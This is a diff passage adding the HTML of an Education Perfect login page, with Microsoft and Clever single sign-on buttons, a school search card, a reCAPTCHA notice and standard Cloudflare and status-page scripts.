+              <div class="divider">
+                <span>or</span>
+              </div>
+
+              <div id="login-button-container" data-federated-csrf="poMY8SWEx_etbcR2"></div>
+              <button id="" class="link-color btn btn-secondary btn-alt-login" disabled>Got a class join code?</button>
+
+                <button class="btn btn-secondary btn-alt-login" id="sso-btn" onclick="return false;" disabled>Log in with your school account (SSO)</button>
+
+              <div id="dynamic-button-wrapper"></div>
+
+  <button id="oidc-login-button" class="login-button btn btn-secondary btn-oidc" data-login-method="UseRedirect" data-identity-provider-id="e0bea5e5-1f3a-4501-b6e4-3406d36069f8">
+    <div class="icon">
+         <img width="24" src="https://static.educationperfect.com/images/auth/ms-logo.svg" alt=""/>
+    </div>
+    <div class="text">Login with Microsoft</div>
+ </button>
+  <button id="oidc-login-button" class="login-button btn btn-secondary btn-oidc" data-login-method="UseRedirect" data-identity-provider-id="71253f39-ab6d-4a65-9697-9b9f65605831">
+    <div class="icon">
+         <img width="24" src="https://static.educationperfect.com/images/auth/clever-logo.svg" alt=""/>
+    </div>
+    <div class="text">Login with Clever</div>
+ </button>
+
+
+              <div>
+              </div>
+
+<a id="forgot-password-btn" class="link-color btn btn-secondary btn-forgot-password" href="#" onclick="return false;" disabled>Forgot password</a>
+</a>
+<a id="privacy-policy-btn" class="link-color btn btn-secondary btn-privacy-button" href="#" onclick="return false;" disabled>Privacy policy</a>
+</a>
+</main>
+            <div class="auth-bottom-header">
+              <div class="grecaptcha-msg-1 hide">
+                This site is protected by reCAPTCHA. <br/>The Google <a href="https://policies.google.com/privacy">Privacy Policy</a> and <a href="https://policies.google.com/terms">Terms of Service</a> apply.
+              </div>
+            </div>
+</section>
+        </div>
+          <div class="flip-card flip-card-back">
+<section class="content-container school-sso-center">
+    <div class="link-back">
+      <button aria-label="Back" onclick="toggleSsoSelection()">
+  <svg role="img" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" aria-label="Back icon" aria-hidden="true" class="EdsIcon_base-theme_2Vikr EdsIcon_variant-type-one--small_pjL2h" style="--eds-icon-color:#182552;margin-right:8px;height:100%;">
+    <g class="EdsIcon_variant-type-one__group_UZVhj">
+      <path data-v-6f928565="" d="M18 11H8.41l3.29-3.29a1 1 0 0 0-1.42-1.42l-5 5a1.01 1.01 0 0 0 0 1.42l5 5a1 1 0 0 0 1.42-1.42L8.4 13H18a1 1 0 0 0 .99-1 1 1 0 0 0-1-1z"></path>
+    </g>
+  </svg>
+  <span>Back</span>
+      </button>
+    </div>
+<main class="card school-sso">
+                <div id="searchSchool">
+  <section>
+  <div class="horizontal-logo-container ">
+    <img class="horizontal-ep-logo" src="https://static.educationperfect.com/images/brand/ep-logos/logo-horizontal.svg" alt="EP">
+  </div>
+    <h2>Select your school account</h2>
+    <div class="row space-between align-center">
+      <label for="school-selection">Your school <span class="required">*</span></label>
+      <button class="cant-find-school" onclick="enableDivById('missingSchool', 'searchSchool')">Can't see your school?</button>
+    </div>
+      <div class="right-input-icon">
+        <div style="display: flex" class="input-addon-group">
+          <div style="position: relative; width: 100%">
+            <input
+              id="school-selection"
+              type="text"
+              placeholder="School name"
+              name="school-selection"
+              onkeyup="onSchoolSearchChange()"
+            />
+          </div>
+      <span id="angleDown" style="display: none" class="icon"><i class="dropdown-icon fa fa-angle-down"></i></span>
+      </div>
+    </div>
+    <div id="matching-school-list" tabindex="-1" class="matching-school-list hidden"></div>
+  </section>
+  
+                </div>
+                <div id="missingSchool">  
+  <section>
+    <div class="cantFindSchoolHidden">
+  <div class="horizontal-logo-container ">
+    <img class="horizontal-ep-logo" src="https://static.educationperfect.com/images/brand/ep-logos/logo-horizontal.svg" alt="EP">
+  </div>
+      <h1>Can't see your school?</h1>
+      <div class="content-spacing">
+        <p>If your school isn't appearing in the search, your school may not be integrated with EP.</p>
+        <p>If you're interested in integrating EP with your SSO setup, please email us at <a href="/cdn-cgi/l/email-protection#34474144445b4640745150415755405d5b5a445146525157401a575b59"><span class="__cf_email__" data-cfemail="6d1e181d1d021f192d0809180e0c190402031d081f0b080e19430e0200">[email&#160;protected]</span></a></p>
+      </div>
+      <button class="btn btn-primary btn-missing-school" onclick="enableDivById('searchSchool', 'missingSchool')" >Log in with email and password</button>
+    </div>
+  </section>
+  
+                </div>
+</main>
+</section>
+          </div>
+      </div>
+    </div>
+
+  <script data-cfasync="false" src="/cdn-cgi/scripts/5c5dd728/cloudflare-static/email-decode.min.js"></script><script src="https://xffm8x6g34lk.statuspage.io/embed/script.js"></script>
+</body>
+</html>
